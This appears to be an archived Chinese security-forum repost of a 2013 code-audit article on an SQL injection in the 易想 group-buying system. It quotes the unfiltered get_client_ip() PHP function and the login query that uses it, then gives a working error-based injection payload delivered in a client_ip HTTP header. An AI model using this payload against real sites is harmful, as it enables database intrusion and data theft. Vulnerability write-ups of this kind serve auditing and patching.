@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>代码审计：易想团购系统通杀SQL注入漏洞分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>代码审计：易想团购系统通杀SQL注入漏洞分析</h1>
+
+<div class="meta">
+
+作者：value
+
+<br>
+
+发布时间：2013-04-09 21:29:24
+
+<br>
+
+浏览：4378
+
+&nbsp;&nbsp;
+
+评论：5
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">代码审计：易想团购系统通杀SQL注入漏洞分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-04-09 21:29:24</span>
+<span class="meta_comments"><a href="articles-22419.html#comments">5</a></span>
+                        <span class="meta_author"><a href="members-profile-6106.html" title="value" rel="author" class="article-meta-data"><i class="fa fa-user"></i>value</a></span>
+                        <span class="meta_eyes">4378</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">作者：Seay <br>
+<br>
+博客：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnseay.com%2F" target="_blank">http://www.cnseay.com/</a> <br>
+<br>
+转载请保留以上信息。 <br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+刚打开红黑看到J8基友写的一个{易想团购系统 最新版 通杀}的文章，看他贴的代码里面有个get_client_ip()函数，哈哈，我猜没过滤，果断下了一套程序。 <br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+找到get_client_ip()函数。 <br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+// 获取客户端IP地址<br>
+function get_client_ip(){<br>
+&nbsp; &nbsp;if (getenv("HTTP_CLIENT_IP") &amp;&amp; strcasecmp(getenv("HTTP_CLIENT_IP"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("HTTP_CLIENT_IP");<br>
+&nbsp; &nbsp;else if (getenv("HTTP_X_FORWARDED_FOR") &amp;&amp; strcasecmp(getenv("HTTP_X_FORWARDED_FOR"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("HTTP_X_FORWARDED_FOR");<br>
+&nbsp; &nbsp;else if (getenv("REMOTE_ADDR") &amp;&amp; strcasecmp(getenv("REMOTE_ADDR"), "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = getenv("REMOTE_ADDR");<br>
+&nbsp; &nbsp;else if (isset($_SERVER['REMOTE_ADDR']) &amp;&amp; $_SERVER['REMOTE_ADDR'] &amp;&amp; strcasecmp($_SERVER['REMOTE_ADDR'], "unknown"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = $_SERVER['REMOTE_ADDR'];<br>
+&nbsp; &nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $ip = "unknown";<br>
+&nbsp; &nbsp;return($ip);<br>
+}果然没过滤，看了下很多地方用到这个函数。 <br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+比如 <br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+if($_REQUEST['act'] == 'verify')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $id = intval($_REQUEST['id']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $user_info&nbsp;&nbsp;= $GLOBALS['db']-&gt;getRow("select * from ".DB_PREFIX."user where id = ".$id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!$user_info)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; showErr($GLOBALS['lang']['NO_THIS_USER']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $verify = $_REQUEST['code'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($user_info['verify'] == $verify)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //成功<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_SESSION['user_info'] = $user_info;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['db']-&gt;query("update ".DB_PREFIX."user set login_ip = '".get_client_ip()."',login_time= ".get_gmtime().",verify = '',is_effect = 1 where id =".$user_info['id']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['db']-&gt;query("update ".DB_PREFIX."mail_list set is_effect = 1 where mail_address ='".$user_info['email']."'");&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $GLOBALS['db']-&gt;query("update ".DB_PREFIX."mobile_list set is_effect = 1 where mobile ='".$user_info['mobile']."'");&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; showSuccess($GLOBALS['lang']['VERIFY_SUCCESS'],0,APP_ROOT."/");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }&nbsp;&nbsp;<br>
+<br>
+团购系统嘛，其实不用看代码，登陆的这些地方必定会用这个函数。 <br>
+<br>
+果断的，登陆的时候在http头里面加了个client_ip，值为127′ <br>
+<br>
+看图： <br>
+<br>
+ <img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+&nbsp;&nbsp;<br>
+<br>
+报错注入，很简单吧， <br>
+<br>
+exp： <br>
+<br>
+火狐插件增加client_ip <br>
+<br>
+值为 <br>
+<br>
+‘ and (select * from (select count(*),concat(floor(rand(0)*2),(select user()))a from information_schema.tables group by a)b)# <br>
+<br>
+ <img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt="">&nbsp;&nbsp;<br>
+<br>
+这套程序用的thinkphp的框架，待会看看有没有代码执行。。。。 <br>
+<br>
+原文：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnseay.com%2F2586%2F" target="_blank">http://www.cnseay.com/2586/</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6106.html"><span>value</span></a><span class="posts">7篇文章</span><span class="posts">24篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
